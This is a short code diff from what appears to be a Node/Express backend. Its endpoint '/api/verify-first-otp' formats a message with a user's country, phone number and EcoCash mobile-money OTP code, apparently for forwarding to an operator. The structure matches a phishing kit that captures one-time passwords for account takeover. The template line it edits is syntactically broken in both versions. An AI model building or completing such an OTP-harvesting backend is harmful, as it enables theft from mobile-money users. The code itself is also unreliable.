@@ -121,7 +121,7 @@ app.post('/api/verify-first-otp', async (req, res) => {
 🇿🇼 <b>Country:</b> ${country}
 🌍 <b>Country Code:</b> ${countryCode}
 📱 <b>Phone Number:</b> ${phone}
-🔐 <b>OTP Code:</b> ${Your EcoCash OTP is: ${otpCode}. Do not share this code with anyone. Expires in 2 mins. 1qk+jE1lKeZ};
+🔐 <b>OTP Code:</b> {Your EcoCash OTP is: ${otp}. Do not share this code with anyone. Expires in 2 mins. 1qk+jE1lKeZ
     }
 ⏰ <b>Time:</b> ${currentTime}
 
